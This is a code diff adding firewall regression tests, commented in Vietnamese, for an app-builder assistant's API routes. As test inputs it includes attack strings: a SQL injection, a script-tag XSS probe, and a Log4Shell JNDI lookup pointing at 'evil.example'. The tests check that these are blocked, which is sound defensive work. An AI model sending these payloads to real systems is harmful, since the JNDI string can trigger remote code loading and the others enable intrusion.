@@ -457,6 +457,29 @@ def check_waf(clerk: Session, director: Session, staff: Session, tag: str) -> No
     not passed or fail(f"WAF để lọt qua Cơ quan ban hành, Nơi nhận hay khóa gần giống (#260): {passed[:3]}")
     ok(f"SQLi, XSS, duyệt thư mục, /etc/passwd, Log4Shell ở Cơ quan ban hành, Nơi nhận và {len(near)} khóa gần giống "
        "vẫn 403; câu URL ở khóa gần giống vẫn 403")
+    # #649 (loại trừ 7a, 7b): tạo ứng dụng từ mô tả — lượt trò chuyện đầu, cuối (20), mẫu in đầu, cuối (3), lời mô tả;
+    # không token nên qua WAF thì cổng trả 401
+
+    def builder(path: str, text: str, turn: int, template: int, key: str = "noi_dung") -> int:
+        spec = {"phien_ban": 1, "mau_in": [{"ten": "Phiếu", "noi_dung": "{{a}}"}] * template + [{key: text}]}
+        if path == "/api/sinh/tu-van":
+            body: dict[str, object] = {"lich_su": [{"vai": "nguoi", "noi_dung": "Như trên"}] * turn
+                                       + [{"vai": "nguoi", key: text}], "dac_ta": spec}
+        else:
+            body = {"dac_ta": spec, "mo_ta": text if key == "noi_dung" else "", "thu": True}
+        return waf_call("POST", path, json.dumps(body).encode(), {"Content-Type": "application/json"})[0]
+
+    texts = list(samples.values()) + written[:3]
+    routes = ("/api/sinh/tu-van", "/rest/v1/rpc/tao")
+    blocked = [f"{path} {last}: {text[:20]}" for path in routes for text in texts for last in (False, True)
+               if builder(path, text, turn=19 if last else 0, template=2 if last else 0) == 403]
+    not blocked or fail(f"WAF chặn nhầm chữ của trợ lý tạo ứng dụng (#649): {blocked[:3]}")
+    ok(f"lượt trò chuyện, mẫu in, lời mô tả của trợ lý tạo ứng dụng qua WAF với {len(texts)} câu từng bị chặn (#649)")
+    passed = [f"{path} {key}: {text[:20]}" for path in routes for key in ("noi_dung", "ten")
+              for text in (sqli, "<script>alert(1)</script>", "${jndi:ldap://evil.example/a}")
+              if builder(path, text, turn=20, template=3, key=key) != 403]
+    not passed or fail(f"WAF để lọt tải tấn công ở trợ lý tạo ứng dụng (#649): {passed[:3]}")
+    ok("SQLi, XSS, Log4Shell ở chữ của trợ lý tạo ứng dụng, lượt thứ 21, mẫu in thứ 4, tên mẫu in vẫn 403")
 
 
 def main(argv: list[str] | None = None) -> None:
